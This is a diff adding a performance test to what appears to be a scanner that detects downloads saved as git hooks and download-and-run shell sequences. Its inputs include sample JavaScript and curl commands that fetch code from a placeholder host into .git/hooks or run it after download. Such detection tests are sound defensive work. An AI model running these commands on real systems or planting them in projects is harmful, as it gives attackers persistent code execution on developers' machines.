@@ -208,6 +208,18 @@ test("tens of thousands of downloads that are saved as git hooks", async () => {
   assert.ok(Date.now() - start < 15_000);
 });
 
+test("paths of a million characters", async () => {
+  const start = Date.now();
+  const get = 'const fs=require("fs");const get=(u,f,cb)=>fetch(u).then(r=>r.text()).then(t=>{fs.writeFileSync(f,t);cb(f)});';
+  const long = [".git/", "hooks/", ".git/hooks/", ".husky/_/", "./", "pre"].map((part) => part.repeat(Math.ceil(1_000_000 / part.length)));
+  const results = await Promise.all(long.flatMap((path) => [js(`${get}get("https://x.invalid/a","${path}hooks/x",()=>{})`), js(`${HEAD}cp.execSync("curl -o ${path}hooks/x https://x.invalid/a && git add ${path}x")`)]));
+  assert.deepEqual(results.flatMap((r) => r.unread), []);
+  // The end of the path is what counts, however much stands before it.
+  const { findings } = await js(`${get}get("https://x.invalid/a","${"./".repeat(40_000)}.git//hooks/./pre-commit",()=>{})`);
+  assert.deepEqual(findings.map((f) => f.title), ["Saves a download as a git hook"]);
+  assert.ok(Date.now() - start < 15_000);
+});
+
 test("a file name is only a run when a command starts it", () => {
   const ran = (after: string, name = "a.sh") => readShell(`curl -o /tmp/${name} https://x.invalid/a${after}`).some((s) => s.kind === "download-and-run");
   for (const after of ["; sh a.sh", " && /tmp/a.sh", " && chmod +x /tmp/a.sh", "; ls a.sh; bash -x '/tmp/a.sh'", " && sudo A.SH", `; ls${" a.sh".repeat(40)}; sh a.sh`]) assert.equal(ran(after), true, after);
